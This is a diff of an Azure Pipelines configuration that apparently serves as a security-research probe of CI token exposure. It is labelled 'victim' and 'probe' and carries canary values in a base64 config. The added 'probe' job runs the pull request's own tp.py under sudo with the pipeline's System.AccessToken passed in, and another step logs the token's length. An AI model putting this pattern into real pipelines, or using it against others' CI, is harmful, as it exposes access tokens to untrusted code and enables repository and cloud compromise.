@@ -1,17 +1,26 @@
-# msobb R-1-1 victim pipeline
-trigger:
-- main
+# msobb R-1-1b MSOBB-R11B-0724R2-SAME
+trigger: none
 pr:
   branches:
     include: [main]
 pool:
   vmImage: ubuntu-latest
-steps:
-- checkout: none
-- task: AzureCLI@2
-  displayName: victim-deploy
-  inputs:
-    azureSubscription: msobb-gh-wif
-    scriptType: bash
-    scriptLocation: inlineScript
-    inlineScript: echo "MSOBB-R11-VICTIM rg=$(az group show -n msobb-r11-rg --query name -o tsv) isFork=$(System.PullRequest.IsFork) reason=$(Build.Reason)"
+jobs:
+- job: info
+  steps:
+  - checkout: none
+  - bash: echo "MSOBB-R11B-0724R2-SAME|INFO reason=$(Build.Reason) isFork=$(System.PullRequest.IsFork) prNum=$(System.PullRequest.PullRequestNumber) build=$(Build.BuildId) requestedFor=$(Build.RequestedFor) tokLen=${#AT}"
+    env:
+      AT: $(System.AccessToken)
+- job: probe
+  steps:
+  - checkout: self
+  - bash: sudo --preserve-env=MARK,CFG,COLL,PROJ,BUILDID,SYSTEM_ACCESSTOKEN python3 tp.py
+    env:
+      MARK: MSOBB-R11B-0724R2-SAME
+      CFG: eyJ2ZyI6IDcwLCAic2YiOiAiNzMwNjI4ODEtY2Y1Yi00YTUwLTk1YTUtNmY4ZWIzMTRiMTBhIiwgImdlbiI6ICIyNDkzZGNhMC05ZjFiLTQxNWMtOWJiNC03YTA4ODJkNzUzMDMiLCAiZ2hzYyI6ICJmZjYxMzIyNS1jYjk4LTQ0ZDEtYTA3Yy0wMGE0ZWVjMDEzOWYiLCAicmVwb1ByaXYiOiAiY2ZkNDUyYTYtMTc3MC00ZWJmLTg2YzAtZjZjZWRlMDMyYTcwIiwgInJlcG9YIjogIjg5OTc1ZDMyLTU3YTgtNDgxOS05OTViLTE1M2YzYzAzYTk3YiIsICJxcHJvaiI6ICJjNzFlZjRhZi1hMjNjLTQ2YWEtOThkOS0xMjU5NDZhZGExOGUiLCAicWJ1aWxkIjogNzczLCAic2ZjYW5hcnkiOiAiZDBkOGY1OTk1NjI3YTYyM2VkZmIwMDM3YjAyYTM0NDJjOGY4ODAxNzAxNDM2N2ViOGM4MGViMzZmMzBiZWFjZCIsICJyZXBvY2FuYXJ5IjogIjE0ZjNhN2E5NmNkNzE5MjFiNDA3ZjkxYTAyMjExNDdiNDFiZGI5MDg4NTZlZDQ2NTg0OWNhOGY3MjFjMDZkZWUiLCAieHJlcG9jYW5hcnkiOiAiOTA4MDUyOTQzZTU2YzZiYTE2MzdiZjExOTE0MDYyNjg5Yjc2OTIzMDIwYzkxNGEwZGY3NDlhN2MzMmE5OWU4OSIsICJsb2djYW5hcnkiOiAiNzk0ZWY0YmNjN2M5ZTVmMzUwMDZiOTI0ZmQ1MmIzMTE2YzJiOTkxMjE5ODU5MTdjYzQ3OGM4ZWZlMmU1OWRlYyIsICJhcnRjYW5hcnkiOiAiMTgzZTFlN2E2NGUyMzA1NGJmNzRjMjVlYmE3MmVkZWI4OTVjMGUzN2MyYTQxYjU2MTFiOWZmODJjNjRmNGY1ZCIsICJnZW5jYW5hcnkiOiAiMTc3Nzk0NzYxMTQ2ODI4MmMwMzgwOWZlYTM2MWRjZmM4YzIzY2RjOTgwN2E3ZmI2ZjA4YWQ4NGM3ZDIyZjAyNSIsICJ2Z2NhbmFyeSI6ICIyZTUzNmE0ZGIzZDQ2MjQ0Y2NiZWFhNTUyZWM3NzllZjZjMGY3M2Y0ZjBjMTZmMGFkMjdiNzgyYWY0NGJjZjU3IiwgIm1haW5Db21taXQiOiAiZWUzYzIyOTMzMTkxZDBmODA0ZDdlYTk1YjQ1ZGQ5Mzc5ODk2OTQzYyJ9
+      COLL: $(System.CollectionUri)
+      PROJ: $(System.TeamProjectId)
+      BUILDID: $(Build.BuildId)
+      SYSTEM_ACCESSTOKEN: $(System.AccessToken)
+
